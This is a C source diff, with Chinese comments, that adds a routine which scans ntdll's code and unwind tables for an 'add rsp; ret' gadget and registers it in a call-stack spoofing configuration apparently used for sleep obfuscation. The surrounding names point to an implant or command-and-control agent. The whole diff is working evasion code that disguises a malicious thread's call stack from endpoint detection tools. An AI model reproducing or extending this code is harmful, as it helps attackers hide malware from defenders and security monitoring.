@@ -292,6 +292,52 @@ static BOOL FindJmpRbxFrame(HMODULE ntdllMod, PVOID* outGad, DWORD* outSize) {
     return FALSE;
 }
 
+/** @brief 在 ntdll .text 中搜索匹配 .pdata 帧大小的 add rsp, imm8; ret 干净尾声帧（供 SleepObf 合成栈使用） */
+static BOOL FindSleepRetFrame(HMODULE ntdllMod, PVOID* outGadget, DWORD* outSize) {
+    SectionInfo       ntText = { 0 };
+    PRUNTIME_FUNCTION table = NULL;
+    DWORD             count = 0;
+
+    if (!GetModuleTextSection(ntdllMod, &ntText) || !GetModulePdata(ntdllMod, &table, &count)) {
+        return FALSE;
+    }
+
+    PBYTE modBase   = (PBYTE)ntdllMod;
+    PBYTE textStart = ntText.addr;
+    PBYTE textEnd   = ntText.addr + ntText.size;
+
+    for (DWORD i = 0; i < count; i++) {
+        PRUNTIME_FUNCTION rf = &table[i];
+        DWORD             frameSize = 0;
+        BYTE              prologSize = 0;
+        if (!CalcUnwindFrameSize(modBase, rf, &frameSize, &prologSize)) {
+            continue;
+        }
+        if (frameSize < 0x28 || frameSize > 0x78 || (frameSize & 0xF) != 8) {
+            continue;
+        }
+
+        PBYTE scanStart = modBase + rf->BeginAddress + prologSize;
+        PBYTE scanEnd   = modBase + rf->EndAddress;
+        if (scanStart < textStart) {
+            scanStart = textStart;
+        }
+        if (scanEnd > textEnd) {
+            scanEnd = textEnd;
+        }
+
+        for (PBYTE p = scanStart; p + 5 <= scanEnd; p++) {
+            if (p[0] == 0x48 && p[1] == 0x83 && p[2] == 0xC4 && p[3] == (BYTE)frameSize && p[4] == 0xC3) {
+                *outGadget = (PVOID)p;
+                *outSize = frameSize;
+                return TRUE;
+            }
+        }
+    }
+
+    return FALSE;
+}
+
 /** @brief 从指定系统模块的导出表（EAT）中收集带合法 call 返回地址的干净中间栈帧 */
 static VOID CollectExportedCallFrames(
     HMODULE      mod,
@@ -460,6 +506,9 @@ BOOL InitSpoofConfig(VOID) {
     if (!FindJmpRbxFrame(pNtdll, &cfg.GadJmpRbx, &cfg.GadFrameSize)) {
         return FALSE;
     }
+    if (!FindSleepRetFrame(pNtdll, &cfg.SleepRetGadget, &cfg.SleepFrameSize)) {
+        return FALSE;
+    }
     if (!ResolveAnchorFrame(pKernel32, (PVOID)API.BaseThreadInitThunk, &cfg.BaseThreadRet, &cfg.BaseThreadSize)) {
         return FALSE;
     }
@@ -492,6 +541,8 @@ BOOL InitSpoofConfig(VOID) {
     for (DWORD i = 0; i < CHARON_SPOOF_POOL_SIZE; i++) {
         g_SpoofConfig.Frame1Pool[i] = cfg.Frame1Pool[i];
     }
+    g_SpoofConfig.SleepRetGadget = cfg.SleepRetGadget;
+    g_SpoofConfig.SleepFrameSize = cfg.SleepFrameSize;
     _WriteBarrier();
     *(volatile PVOID*)&g_SpoofConfig.GadJmpRbx = cfg.GadJmpRbx;
 
